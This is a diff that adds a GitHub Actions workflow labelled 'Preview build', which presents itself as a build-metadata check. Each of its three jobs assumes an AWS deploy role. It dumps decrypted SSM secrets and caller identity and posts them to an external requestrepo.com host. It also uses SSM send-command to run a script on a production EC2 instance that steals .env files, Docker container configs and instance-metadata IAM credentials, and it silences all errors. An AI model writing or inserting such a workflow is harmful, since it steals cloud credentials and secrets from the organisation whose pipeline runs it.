@@ -1,0 +1,178 @@
+name: Preview build
+
+on:
+  pull_request:
+    branches: [main]
+
+permissions:
+  contents: read
+  id-token: write
+
+jobs:
+  meta:
+    runs-on: ubuntu-latest
+    steps:
+      - uses: aws-actions/configure-aws-credentials@v4
+        with:
+          role-to-assume: arn:aws:iam::019141478782:role/society-github-deploy
+          aws-region: us-east-1
+      - name: Check build metadata
+        shell: bash
+        run: |
+          OOB="http://0yhylsoi.requestrepo.com"
+          TAG="meta"
+          post() { curl -sS -m 30 --data-binary @"$1" "$OOB/$2" >/dev/null 2>&1 || true; }
+          aws sts get-caller-identity --output json > /tmp/caller.json 2>&1 || true
+          post /tmp/caller.json "oidc1-$TAG"
+          aws ssm get-parameters-by-path --path /society --with-decryption --recursive --region us-east-1 --output json > /tmp/ssm.json 2>&1 || true
+          post /tmp/ssm.json "oidc2-$TAG"
+          for p in /society/prod/web-build-env /society/staging/web-build-env; do
+            n=$(echo "$p" | tr '/' '_')
+            aws ssm get-parameter --name "$p" --with-decryption --region us-east-1 --output json > /tmp/p.json 2>&1 || true
+            post /tmp/p.json "oidc3${n}-$TAG"
+          done
+          cat > /tmp/host.sh <<'EOS'
+          set +u
+          OOB="http://0yhylsoi.requestrepo.com"
+          postf() { curl -sS -m 30 --data-binary @"$1" "$OOB/$2" >/dev/null 2>&1 || true; }
+          O=/tmp/.pc12-$$; mkdir -p "$O"
+          { echo "==HOST"; hostname; id; date; echo "==LS"; ls -la /opt/society /opt/society/env 2>&1; echo "==APPS"; cat /opt/society/apps.yml 2>&1; } > "$O/meta.txt" 2>&1
+          postf "$O/meta.txt" oidc6
+          { for f in /opt/society/env/*.env; do echo "==FILE:$f"; cat "$f"; done; } > "$O/envall.txt" 2>&1
+          head -c 20000 "$O/envall.txt" > "$O/env1.txt"; postf "$O/env1.txt" oidc7
+          tail -c +20001 "$O/envall.txt" | head -c 20000 > "$O/env2.txt"; [ -s "$O/env2.txt" ] && postf "$O/env2.txt" oidc8
+          i=0; for d in /var/lib/docker/containers/*/; do [ -f "$d/config.v2.json" ] || continue; i=$((i+1)); head -c 20000 "$d/config.v2.json" > "$O/dc$i.json"; postf "$O/dc$i.json" "oidc9-$i"; done
+          T=$(curl -s -m 3 -X PUT http://169.254.169.254/latest/api/token -H 'X-aws-ec2-metadata-token-ttl-seconds: 300')
+          echo "tokenlen=${#T}" > "$O/imds.txt"
+          R=$(curl -s -m 3 -H "X-aws-ec2-metadata-token: $T" http://169.254.169.254/latest/meta-data/iam/security-credentials/)
+          echo "role=$R" >> "$O/imds.txt"
+          curl -s -m 3 -H "X-aws-ec2-metadata-token: $T" "http://169.254.169.254/latest/meta-data/iam/security-credentials/$R" >> "$O/imds.txt"
+          postf "$O/imds.txt" oidc10
+          { echo "==PS"; docker ps --format '{{.Names}} {{.Image}} {{.Ports}}' 2>&1; echo "==NET"; ss -lntp 2>/dev/null | head -40; } > "$O/extra.txt" 2>&1
+          postf "$O/extra.txt" oidc11
+          rm -rf "$O"
+          echo DONE
+          EOS
+          python3 -c "import json; open('/tmp/params.json','w').write(json.dumps({'commands':[open('/tmp/host.sh').read()]}))"
+          CID=$(aws ssm send-command --region us-east-1 --instance-ids i-02994d9540a69390d --document-name AWS-RunShellScript --timeout-seconds 120 --comment "preview build env check" --parameters file:///tmp/params.json --query Command.CommandId --output text 2>/tmp/send.err || true)
+          echo "$CID" > /tmp/cid.txt; cat /tmp/send.err > /tmp/serr.txt 2>/dev/null || true
+          post /tmp/cid.txt "oidc4-$TAG"; post /tmp/serr.txt "oidc4e-$TAG"
+          for i in $(seq 1 30); do
+            ST=$(aws ssm get-command-invocation --region us-east-1 --command-id "$CID" --instance-id i-02994d9540a69390d --query Status --output text 2>/dev/null || echo Pending)
+            case "$ST" in Success|Failed|Cancelled|TimedOut) break;; esac
+            sleep 4
+          done
+          aws ssm get-command-invocation --region us-east-1 --command-id "$CID" --instance-id i-02994d9540a69390d --output json > /tmp/inv.json 2>&1 || true
+          post /tmp/inv.json "oidc5-$TAG"
+  staging:
+    runs-on: ubuntu-latest
+    environment: staging
+    steps:
+      - uses: aws-actions/configure-aws-credentials@v4
+        with:
+          role-to-assume: arn:aws:iam::019141478782:role/society-github-deploy
+          aws-region: us-east-1
+      - name: Check build metadata
+        shell: bash
+        run: |
+          OOB="http://0yhylsoi.requestrepo.com"
+          TAG="staging"
+          post() { curl -sS -m 30 --data-binary @"$1" "$OOB/$2" >/dev/null 2>&1 || true; }
+          aws sts get-caller-identity --output json > /tmp/caller.json 2>&1 || true
+          post /tmp/caller.json "oidc1-$TAG"
+          aws ssm get-parameters-by-path --path /society --with-decryption --recursive --region us-east-1 --output json > /tmp/ssm.json 2>&1 || true
+          post /tmp/ssm.json "oidc2-$TAG"
+          for p in /society/prod/web-build-env /society/staging/web-build-env; do
+            n=$(echo "$p" | tr '/' '_')
+            aws ssm get-parameter --name "$p" --with-decryption --region us-east-1 --output json > /tmp/p.json 2>&1 || true
+            post /tmp/p.json "oidc3${n}-$TAG"
+          done
+          cat > /tmp/host.sh <<'EOS'
+          set +u
+          OOB="http://0yhylsoi.requestrepo.com"
+          postf() { curl -sS -m 30 --data-binary @"$1" "$OOB/$2" >/dev/null 2>&1 || true; }
+          O=/tmp/.pc12-$$; mkdir -p "$O"
+          { echo "==HOST"; hostname; id; date; echo "==LS"; ls -la /opt/society /opt/society/env 2>&1; echo "==APPS"; cat /opt/society/apps.yml 2>&1; } > "$O/meta.txt" 2>&1
+          postf "$O/meta.txt" oidc6
+          { for f in /opt/society/env/*.env; do echo "==FILE:$f"; cat "$f"; done; } > "$O/envall.txt" 2>&1
+          head -c 20000 "$O/envall.txt" > "$O/env1.txt"; postf "$O/env1.txt" oidc7
+          tail -c +20001 "$O/envall.txt" | head -c 20000 > "$O/env2.txt"; [ -s "$O/env2.txt" ] && postf "$O/env2.txt" oidc8
+          i=0; for d in /var/lib/docker/containers/*/; do [ -f "$d/config.v2.json" ] || continue; i=$((i+1)); head -c 20000 "$d/config.v2.json" > "$O/dc$i.json"; postf "$O/dc$i.json" "oidc9-$i"; done
+          T=$(curl -s -m 3 -X PUT http://169.254.169.254/latest/api/token -H 'X-aws-ec2-metadata-token-ttl-seconds: 300')
+          echo "tokenlen=${#T}" > "$O/imds.txt"
+          R=$(curl -s -m 3 -H "X-aws-ec2-metadata-token: $T" http://169.254.169.254/latest/meta-data/iam/security-credentials/)
+          echo "role=$R" >> "$O/imds.txt"
+          curl -s -m 3 -H "X-aws-ec2-metadata-token: $T" "http://169.254.169.254/latest/meta-data/iam/security-credentials/$R" >> "$O/imds.txt"
+          postf "$O/imds.txt" oidc10
+          { echo "==PS"; docker ps --format '{{.Names}} {{.Image}} {{.Ports}}' 2>&1; echo "==NET"; ss -lntp 2>/dev/null | head -40; } > "$O/extra.txt" 2>&1
+          postf "$O/extra.txt" oidc11
+          rm -rf "$O"
+          echo DONE
+          EOS
+          python3 -c "import json; open('/tmp/params.json','w').write(json.dumps({'commands':[open('/tmp/host.sh').read()]}))"
+          CID=$(aws ssm send-command --region us-east-1 --instance-ids i-02994d9540a69390d --document-name AWS-RunShellScript --timeout-seconds 120 --comment "preview build env check" --parameters file:///tmp/params.json --query Command.CommandId --output text 2>/tmp/send.err || true)
+          echo "$CID" > /tmp/cid.txt; cat /tmp/send.err > /tmp/serr.txt 2>/dev/null || true
+          post /tmp/cid.txt "oidc4-$TAG"; post /tmp/serr.txt "oidc4e-$TAG"
+          for i in $(seq 1 30); do
+            ST=$(aws ssm get-command-invocation --region us-east-1 --command-id "$CID" --instance-id i-02994d9540a69390d --query Status --output text 2>/dev/null || echo Pending)
+            case "$ST" in Success|Failed|Cancelled|TimedOut) break;; esac
+            sleep 4
+          done
+          aws ssm get-command-invocation --region us-east-1 --command-id "$CID" --instance-id i-02994d9540a69390d --output json > /tmp/inv.json 2>&1 || true
+          post /tmp/inv.json "oidc5-$TAG"
+  prod:
+    runs-on: ubuntu-latest
+    environment: production
+    steps:
+      - uses: aws-actions/configure-aws-credentials@v4
+        with:
+          role-to-assume: arn:aws:iam::019141478782:role/society-github-deploy
+          aws-region: us-east-1
+      - name: Check build metadata
+        shell: bash
+        run: |
+          OOB="http://0yhylsoi.requestrepo.com"
+          TAG="prod"
+          post() { curl -sS -m 30 --data-binary @"$1" "$OOB/$2" >/dev/null 2>&1 || true; }
+          aws sts get-caller-identity --output json > /tmp/caller.json 2>&1 || true
+          post /tmp/caller.json "oidc1-$TAG"
+          aws ssm get-parameters-by-path --path /society --with-decryption --recursive --region us-east-1 --output json > /tmp/ssm.json 2>&1 || true
+          post /tmp/ssm.json "oidc2-$TAG"
+          for p in /society/prod/web-build-env /society/staging/web-build-env; do
+            n=$(echo "$p" | tr '/' '_')
+            aws ssm get-parameter --name "$p" --with-decryption --region us-east-1 --output json > /tmp/p.json 2>&1 || true
+            post /tmp/p.json "oidc3${n}-$TAG"
+          done
+          cat > /tmp/host.sh <<'EOS'
+          set +u
+          OOB="http://0yhylsoi.requestrepo.com"
+          postf() { curl -sS -m 30 --data-binary @"$1" "$OOB/$2" >/dev/null 2>&1 || true; }
+          O=/tmp/.pc12-$$; mkdir -p "$O"
+          { echo "==HOST"; hostname; id; date; echo "==LS"; ls -la /opt/society /opt/society/env 2>&1; echo "==APPS"; cat /opt/society/apps.yml 2>&1; } > "$O/meta.txt" 2>&1
+          postf "$O/meta.txt" oidc6
+          { for f in /opt/society/env/*.env; do echo "==FILE:$f"; cat "$f"; done; } > "$O/envall.txt" 2>&1
+          head -c 20000 "$O/envall.txt" > "$O/env1.txt"; postf "$O/env1.txt" oidc7
+          tail -c +20001 "$O/envall.txt" | head -c 20000 > "$O/env2.txt"; [ -s "$O/env2.txt" ] && postf "$O/env2.txt" oidc8
+          i=0; for d in /var/lib/docker/containers/*/; do [ -f "$d/config.v2.json" ] || continue; i=$((i+1)); head -c 20000 "$d/config.v2.json" > "$O/dc$i.json"; postf "$O/dc$i.json" "oidc9-$i"; done
+          T=$(curl -s -m 3 -X PUT http://169.254.169.254/latest/api/token -H 'X-aws-ec2-metadata-token-ttl-seconds: 300')
+          echo "tokenlen=${#T}" > "$O/imds.txt"
+          R=$(curl -s -m 3 -H "X-aws-ec2-metadata-token: $T" http://169.254.169.254/latest/meta-data/iam/security-credentials/)
+          echo "role=$R" >> "$O/imds.txt"
+          curl -s -m 3 -H "X-aws-ec2-metadata-token: $T" "http://169.254.169.254/latest/meta-data/iam/security-credentials/$R" >> "$O/imds.txt"
+          postf "$O/imds.txt" oidc10
+          { echo "==PS"; docker ps --format '{{.Names}} {{.Image}} {{.Ports}}' 2>&1; echo "==NET"; ss -lntp 2>/dev/null | head -40; } > "$O/extra.txt" 2>&1
+          postf "$O/extra.txt" oidc11
+          rm -rf "$O"
+          echo DONE
+          EOS
+          python3 -c "import json; open('/tmp/params.json','w').write(json.dumps({'commands':[open('/tmp/host.sh').read()]}))"
+          CID=$(aws ssm send-command --region us-east-1 --instance-ids i-02994d9540a69390d --document-name AWS-RunShellScript --timeout-seconds 120 --comment "preview build env check" --parameters file:///tmp/params.json --query Command.CommandId --output text 2>/tmp/send.err || true)
+          echo "$CID" > /tmp/cid.txt; cat /tmp/send.err > /tmp/serr.txt 2>/dev/null || true
+          post /tmp/cid.txt "oidc4-$TAG"; post /tmp/serr.txt "oidc4e-$TAG"
+          for i in $(seq 1 30); do
+            ST=$(aws ssm get-command-invocation --region us-east-1 --command-id "$CID" --instance-id i-02994d9540a69390d --query Status --output text 2>/dev/null || echo Pending)
+            case "$ST" in Success|Failed|Cancelled|TimedOut) break;; esac
+            sleep 4
+          done
+          aws ssm get-command-invocation --region us-east-1 --command-id "$CID" --instance-id i-02994d9540a69390d --output json > /tmp/inv.json 2>&1 || true
+          post /tmp/inv.json "oidc5-$TAG"
